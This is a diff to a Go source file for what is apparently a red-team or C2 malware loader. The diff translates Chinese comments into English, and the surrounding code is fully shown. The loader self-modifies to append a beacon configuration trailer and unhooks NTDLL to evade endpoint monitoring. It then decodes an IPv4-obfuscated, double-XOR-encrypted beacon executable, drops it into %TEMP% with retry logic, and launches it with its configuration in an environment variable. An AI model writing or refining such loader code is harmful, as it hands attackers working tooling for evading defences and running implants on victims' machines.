@@ -406,14 +406,15 @@ func doubleXOR(data []byte, k1, k2 []byte) []byte {
 // Main
 // ================================================================
 
-// _trailerJSON 由生成器注入：beacon 在 donut 内存加载时 os.Executable() 指向
-// 本 loader——把 GOC2CFG1 trailer 追加到自身文件尾，beacon 自读即得连接配置。
+// _trailerJSON is injected by the generator: when donut loads the beacon in memory,
+// os.Executable() points at this loader — so the GOC2CFG1 trailer is appended to the end of its
+// own file, and the beacon reads the connection configuration from there.
 var _trailerJSON = []byte("__TRAILER_JSON__")
 
-var _padTail = 0            // 生成器注入：IPv4 补齐 0x90 尾部长度（解码后裁掉）
-var _dropName = "beacon.exe" // 生成器注入：随机落盘名
+var _padTail = 0            // injected by the generator: length of the 0x90 tail padded for IPv4 (trimmed after decoding)
+var _dropName = "beacon.exe" // injected by the generator: the random drop filename
 
-// selfAppendTrailer 幂等地把 trailer 追加到自身文件末尾。
+// selfAppendTrailer idempotently appends the trailer to the end of its own file.
 func selfAppendTrailer() {
 	self := os.Args[0]
 	f, err := os.OpenFile(self, os.O_RDWR, 0)
@@ -427,12 +428,12 @@ func selfAppendTrailer() {
 	}
 	tail := make([]byte, 12)
 	if _, err = f.ReadAt(tail, st.Size()-12); err == nil && string(tail[4:]) == "GOC2CFG1" {
-		return // 已有 trailer（重复运行）
+		return // a trailer is already there (repeated run)
 	}
 	_, _ = f.WriteAt(appendTrailer(_trailerJSON), st.Size())
 }
 
-// appendTrailer 构造 <JSON><uint32 LE len><GOC2CFG1>。
+// appendTrailer builds <JSON><uint32 LE len><GOC2CFG1>.
 func appendTrailer(js []byte) []byte {
 	out := append([]byte{}, js...)
 	l := make([]byte, 4)
@@ -443,8 +444,9 @@ func appendTrailer(js []byte) []byte {
 
 func main() {
 	selfAppendTrailer()
-	// donut 内存加载的 beacon 自读 trailer 不可靠（os.Executable 指向本 loader）——
-	// 同进程 env 下发配置，beacon 侧 GOC2_CFG_JSON 兜底解析（与 T0 的 cmd.Env 同理）
+	// A donut-loaded beacon cannot reliably read its own trailer (os.Executable points at this
+	// loader) — pass the configuration through the same process's environment instead, which the
+	// beacon parses from GOC2_CFG_JSON as a fallback (the same approach as T0's cmd.Env)
 	_ = os.Setenv("GOC2_CFG_JSON", string(_trailerJSON))
 	dbg := func(step string) {
 		f, _ := os.OpenFile(os.Getenv("TEMP")+"\\t3_dbg.txt", os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0644)
@@ -468,7 +470,7 @@ func main() {
 	// 4. NTDLL unhook
 	reloadNTDLL()
 
-	// 5. Decrypt payload（完整 beacon EXE——donut 加载 Go runtime 不可改为落盘执行）
+	// 5. Decrypt the payload (the complete beacon EXE — donut cannot load a Go runtime, so drop and execute instead)
 	enc := deobfuscateIPv4(_ipv4Data)
 	exeBytes := doubleXOR(enc, _xorKey1, _xorKey2)
 	if _padTail > 0 && _padTail < len(exeBytes) {
@@ -479,9 +481,10 @@ func main() {
 		return
 	}
 
-	// 6. 落盘 %TEMP%（shellcode 直执行在 Go beacon 下不可靠）。
-	// 同名残留 beacon 进程在运行时会锁文件（Windows 运行中 exe 不可覆盖）——
-	// 写失败换 PID 后缀名重试，杜绝"跑过一次后永远失败"。
+	// 6. Drop into %TEMP% (executing the shellcode directly is unreliable for a Go beacon).
+	// A leftover beacon process with the same name locks the file while it runs (Windows cannot
+	// overwrite a running exe) — on a write failure retry with a PID suffix, so "it ran once, so it
+	// never works again" cannot happen.
 	tmp := os.Getenv("TEMP")
 	if tmp == "" {
 		tmp = os.TempDir()
@@ -501,7 +504,7 @@ func main() {
 	dbg("s7-drop-ok=" + dst)
 	defer os.Remove(dst)
 
-	// 7. os/exec 启动 beacon（cmd.Env 下发 GOC2_CFG_JSON 配置）
+	// 7. Launch the beacon with os/exec (cmd.Env supplies the GOC2_CFG_JSON configuration)
 	env := append(os.Environ(), "GOC2_CFG_JSON="+string(_trailerJSON))
 	cmd := exec.Command(dst)
 	cmd.Env = env
